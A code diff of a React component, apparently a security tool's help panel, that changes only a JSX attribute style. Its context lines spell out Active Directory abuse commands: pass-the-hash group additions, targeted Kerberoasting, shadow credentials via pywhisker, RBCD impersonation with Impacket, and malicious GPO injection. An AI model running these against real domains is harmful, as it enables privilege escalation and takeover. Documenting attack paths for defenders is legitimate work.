@@ -33,7 +33,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         cleartext or prompted interactively if omitted from the command line:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'net rpc group addmem "TargetGroup" "TargetUser" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"'
                         }
@@ -45,7 +45,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         hash is not known, use 'ffffffffffffffffffffffffffffffff'.
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'pth-net rpc group addmem "TargetGroup" "TargetUser" -U "DOMAIN"/"ControlledUser"%"LMhash":"NThash" -S "DomainController"'
                         }
@@ -55,7 +55,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         Finally, verify that the user was successfully added to the group:
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'net rpc group members "TargetGroup" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"'
                         }
@@ -72,7 +72,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         <Link href='https://github.com/ShutdownRepo/targetedKerberoast'>targetedKerberoast.py</Link>.
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {"targetedKerberoast.py -v -d 'domain.local' -u 'controlledUser' -p 'ItsPassword'"}
                     </Typography>
 
@@ -93,7 +93,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         <Link href='https://github.com/ShutdownRepo/pywhisker'>pyWhisker</Link>.
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'pywhisker.py -d "domain.local" -u "controlledAccount" -p "somepassword" --target "targetAccount" --action "add"'
                         }
@@ -113,7 +113,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         First, if an attacker does not control an account with an SPN set, a new attacker-controlled
                         computer account can be added with Impacket's addcomputer.py example script:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "addcomputer.py -method LDAPS -computer-name 'ATTACKERSYSTEM$' -computer-pass 'Summer2018!' -dc-host $DomainController -domain-netbios $DOMAIN 'domain/user:password'"
                         }
@@ -122,7 +122,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         We now need to configure the target object so that the attacker-controlled computer can delegate
                         to it. Impacket's rbcd.py script can be used for that purpose:
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "rbcd.py -delegate-from 'ATTACKERSYSTEM$' -delegate-to 'TargetComputer' -action 'write' 'domain/user:password'"
                         }
@@ -131,7 +131,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         And finally we can get a service ticket for the service name (sname) we want to "pretend" to be
                         "admin" for. Impacket's getST.py example script can be used for that purpose.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             "getST.py -spn 'cifs/targetcomputer.testlab.local' -impersonate 'admin' 'domain/attackersystem$:Summer2018!'"
                         }
@@ -145,7 +145,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         To abuse this permission, use{' '}
                         <Link href='https://github.com/ShutdownRepo/pywhisker'>pyWhisker</Link>.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'pywhisker.py -d "domain.local" -u "controlledAccount" -p "somepassword" --target "targetAccount" --action "add"'
                         }
@@ -176,7 +176,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         configuration to a specific target.
                     </Typography>
 
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {'[MODULECONFIG]\n' +
                             'name = Scheduled Tasks\n' +
                             'type = computer\n' +
@@ -194,7 +194,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         Save this configuration as Scheduled_task_add.ini, then inject it into the target GPO with the
                         'inject' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py gpo inject -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -m Scheduled_task_add.ini -n "TARGETGPO"'
                         }
@@ -246,7 +246,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         <Link href='https://github.com/synacktiv/GroupPolicyBackdoor'>GroupPolicyBackdoor.py</Link> for
                         this. For example, first inject the malicious configuration with the 'inject' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py gpo inject -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -m Scheduled_task_add.ini -n "TARGETGPO"'
                         }
@@ -254,7 +254,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                     <Typography variant='body2'>
                         Then link the modified GPO to the OU with the 'link' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py links link -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -o "OU=SERVERS,DC=corp,DC=com" -n "TARGETGPO"'
                         }
@@ -298,7 +298,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         <Link href='https://github.com/synacktiv/GroupPolicyBackdoor'>GroupPolicyBackdoor.py</Link> for
                         this. For example, first inject the malicious configuration with the 'inject' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py gpo inject -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -m Scheduled_task_add.ini -n "TARGETGPO"'
                         }
@@ -306,7 +306,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                     <Typography variant='body2'>
                         Then link the modified GPO to the domain with the 'link' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py links link -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -o "DC=corp,DC=com" -n "TARGETGPO"'
                         }
@@ -407,7 +407,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                         <Link href='https://github.com/synacktiv/GroupPolicyBackdoor'>GroupPolicyBackdoor.py</Link> for
                         this. For example, first inject the malicious configuration with the 'inject' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py gpo inject -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -m Scheduled_task_add.ini -n "TARGETGPO"'
                         }
@@ -415,7 +415,7 @@ const LinuxAbuse: FC<EdgeInfoProps> = ({ targetType }) => {
                     <Typography variant='body2'>
                         Then link the modified GPO to the site object with the 'link' command.
                     </Typography>
-                    <Typography component={'pre'}>
+                    <Typography component='pre'>
                         {
                             'python3 gpb.py links link -d "corp.com" --dc "dc.corp.com" -u "user" -p "password" -o "CN=Default-First-Site-Name,CN=Sites,CN=Configuration,DC=corp,DC=com" -n "TARGETGPO"'
                         }
